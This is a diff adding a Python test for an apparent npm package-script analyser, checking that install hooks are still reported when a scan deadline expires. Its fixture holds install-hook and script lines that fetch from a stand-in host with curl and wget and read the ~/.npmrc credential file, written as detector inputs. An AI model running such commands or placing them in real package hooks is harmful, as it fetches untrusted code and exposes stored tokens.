@@ -24,6 +24,7 @@ from boomstack.features.schema import (
     KIND_SCRIPT_URL,
 )
 from boomstack.features.scripts import _lex, analyse_scripts, hook_line, resolve_script_file
+from tests.conftest import ExpiresAfter
 
 # Archive path -> text, as extraction passes it; None means the file was not read.
 JS = {
@@ -244,3 +245,26 @@ def test_splitting_a_very_long_line_takes_no_time(line):
     started = time.perf_counter()
     _lex(line)
     assert time.perf_counter() - started < 5
+
+
+def test_following_scripts_stops_at_the_deadline_but_every_hook_is_listed():
+    manifest = {"scripts": {"preinstall": "sh a.sh", "postinstall": "curl http://192.0.2.1/x"}}
+    script = "wget http://192.0.2.1/y\n" + "echo\n" * 1000 + "cat ~/.npmrc\n"
+
+    def found(deadline):
+        observations = analyse_scripts(
+            manifest,
+            "{}",
+            "package/package.json",
+            "package",
+            {"package/a.sh": script},
+            False,
+            deadline,
+        )
+        return [(o.kind, o.path) for o in observations]
+
+    everything, partial, nothing = (found(ExpiresAfter(checks)) for checks in (10_000, 100, 0))
+    assert (KIND_SCRIPT_NETWORK, "package/a.sh") in partial
+    assert (KIND_SCRIPT_SENSITIVE_PATH, "package/a.sh") in everything
+    assert (KIND_SCRIPT_SENSITIVE_PATH, "package/a.sh") not in partial
+    assert nothing == [(KIND_HOOK, "package/package.json")] * 2
